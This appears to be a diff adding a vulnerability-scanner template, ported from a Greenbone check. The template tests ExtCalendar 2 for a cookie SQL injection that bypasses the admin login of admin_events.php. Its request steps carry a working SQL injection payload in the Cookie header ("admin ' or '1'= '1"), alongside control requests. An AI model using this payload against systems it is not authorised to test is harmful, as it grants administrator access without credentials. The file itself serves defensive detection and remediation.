@@ -1,0 +1,129 @@
+# ExtCalendar 2 admin_events.php cookie SQL injection authentication bypass
+#
+# ExtCalendar 2 builds its admin login query from the ext20_username and ext20_password cookies without escaping, so
+# a quote-or condition logs in without credentials.
+#
+# Detection (benign real-exploitation proof, QoD 75): under /ext, /calendar and the web root, calendar.php must carry
+# "Powered by" or "ExtCalendar". The feed then requests admin_events.php three times with a Cookie header: none
+# (control), an always-false condition ("or '1'= '2") and the always-true condition ("or '1'= '1"). The bypass is
+# proven when only the always-true cookie returns the admin page, which carries "Event Administration" and "Logout",
+# while the two other requests do not. Read-only: the admin page is only fetched.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_extcalender_sql_inj_n_auth_bypass_vuln.nasl (GPL-2.0-only).
+# Improvement over the NASL: a request without cookie and one with an always-false condition must be refused, so a
+# page that shows the admin screen to anyone cannot match.
+uid: 96d092d9-2a38-4ad7-a2b2-5247c18ba413
+name: "ExtCalendar 2 admin_events.php cookie SQL injection authentication bypass"
+description: |
+  Tests ExtCalendar 2 for the SQL injection in the ext20_username and ext20_password cookies that bypasses the admin
+  login of admin_events.php.
+
+  Under /ext, /calendar and the web root, the feed checks that the calendar home page is ExtCalendar, then requests
+  admin_events.php without cookie, with an always-false quote condition and with an always-true quote condition. The
+  bypass is confirmed when only the always-true condition returns the Event Administration page with its Logout link.
+  No data is changed.
+cves: []
+severity: high
+category: auth-bypass
+confidence_base: 0.30
+tags: [extcalendar, php, sqli, auth-bypass]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2011/gb_extcalender_sql_inj_n_auth_bypass_vuln.nasl (GPL-2.0-only)
+  - "https://www.exploit-db.com/search?q=ExtCalendar"
+
+steps:
+  - id: init-home
+    action: set_var
+    var_name: home
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["/ext", "/calendar", ""]
+      var: adir
+
+  - id: init-ctrl
+    action: set_var
+    var_name: ctrl
+    var_value: {status: 0, body: ""}
+
+  - id: init-neg
+    action: set_var
+    var_name: neg
+    var_value: {status: 0, body: ""}
+
+  - id: init-bypass
+    action: set_var
+    var_name: bypass
+    var_value: {status: 0, body: ""}
+
+  - id: home
+    action: http_request
+    method: GET
+    path: "{{adir}}/calendar.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: home
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{adir}}/admin_events.php"
+    port: "{{port}}"
+    condition: "home.status == 200 && (home.body.contains(\">Powered by\") || home.body.contains(\">ExtCalendar\"))"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctrl
+
+  - id: always-false
+    action: http_request
+    method: GET
+    path: "{{adir}}/admin_events.php"
+    headers:
+      Cookie: "ext20_username=admin ' or '1'= '2; ext20_password=admin ' or '1'= '2"
+    port: "{{port}}"
+    condition: "ctrl.status != 0"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: neg
+
+  - id: always-true
+    action: http_request
+    method: GET
+    path: "{{adir}}/admin_events.php"
+    headers:
+      Cookie: "ext20_username=admin ' or '1'= '1; ext20_password=admin ' or '1'= '1"
+    port: "{{port}}"
+    condition: "ctrl.status != 0"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: bypass
+
+  - id: verdict
+    action: script
+    code: |
+      let admin = |r| { type_of(r.body) == "string" && r.body.contains(">Event Administration<") && r.body.contains(">Logout") };
+      #{ ok: ctrl.status != 0 && neg.status != 0 && bypass.status == 200
+             && !admin.call(ctrl) && !admin.call(neg) && admin.call(bypass) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "ExtCalendar 2 admin_events.php cookie SQL injection authentication bypass"
+        description: "The ext20_username and ext20_password cookies of ExtCalendar 2 were placed in the admin login SQL query without escaping: a cookie with an always-true quote condition returned the Event Administration page, while no cookie and an always-false condition did not. An attacker gets administrator access without credentials."
+        remediation: "Escape the cookie values or use prepared statements in the admin login check, and upgrade or replace ExtCalendar 2, which is no longer maintained."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{adir}}/admin_events.php returned the Event Administration page for the cookie condition \"or '1'= '1\" and not for no cookie or \"or '1'= '2\""
+      stop: true
